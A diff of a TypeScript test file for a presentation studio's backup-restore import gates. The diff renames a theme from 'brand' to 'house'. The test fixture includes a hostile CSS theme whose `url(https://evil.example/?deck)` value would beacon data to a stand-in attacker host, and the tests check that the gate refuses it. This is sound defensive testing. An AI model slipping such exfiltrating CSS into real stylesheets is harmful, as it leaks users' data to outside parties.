@@ -33,11 +33,11 @@ beforeEach(async () => {
 });
 
 async function hostileBackup(): Promise<Blob> {
-	saveSource('deck-aaa', '---\ntheme: brand\n---\n\n# Quarterly plan\n\nHello.');
+	saveSource('deck-aaa', '---\npalette: house\n---\n\n# Quarterly plan\n\nHello.');
 	const state = exportStudioState();
 	state.index.push({ id: 'deck-aaa', title: 'Quarterly plan', builtin: false });
 	importStudioState(state, T0);
-	await saveStudioTheme({ name: 'brand', label: 'Brand', essentials: {}, css: theme('brand') });
+	await saveStudioTheme({ name: 'house', label: 'House', essentials: {}, css: theme('house') });
 	// A measured false positive of the css-scheme rule (import-gate.ts): it must still restore.
 	await saveStudioTheme({ name: 'code', label: 'Code', essentials: {}, css: theme('code', ':root { --code-javascript: #f0db4f; }') });
 	await saveStudioTheme({ name: 'beacon', label: 'Beacon', essentials: {}, css: theme('beacon', ':root { --leak: url(https://evil.example/?deck); }') });
@@ -53,7 +53,7 @@ describe('restoreWorkspace — the import gates, per item', () => {
 	it('restores everything else and names each refused item', async () => {
 		const summary = await restoreWorkspace(await hostileBackup(), T0 + 60_000);
 
-		expect((await listStudioThemes()).map((t) => t.name).sort()).toEqual(['brand', 'code']);
+		expect((await listStudioThemes()).map((t) => t.name).sort()).toEqual(['code', 'house']);
 		expect((await listStudioComponents()).map((c) => c.name)).toEqual(['card']);
 		expect(summary.themes).toBe(2);
 		expect(summary.components).toBe(1);
@@ -66,7 +66,7 @@ describe('restoreWorkspace — the import gates, per item', () => {
 	});
 
 	it('a clean backup restores in full with nothing refused', async () => {
-		await saveStudioTheme({ name: 'brand', label: 'Brand', essentials: {}, css: theme('brand') });
+		await saveStudioTheme({ name: 'house', label: 'House', essentials: {}, css: theme('house') });
 		await saveStudioComponent({ name: 'card', css: 'section.card { gap: 2px; }', skeleton: '<!-- @meta{class=card} -->\n\n## Card' });
 		const blob = await packWorkspace(T0);
 		for (const a of await listAssets()) await deleteAsset(a.id);
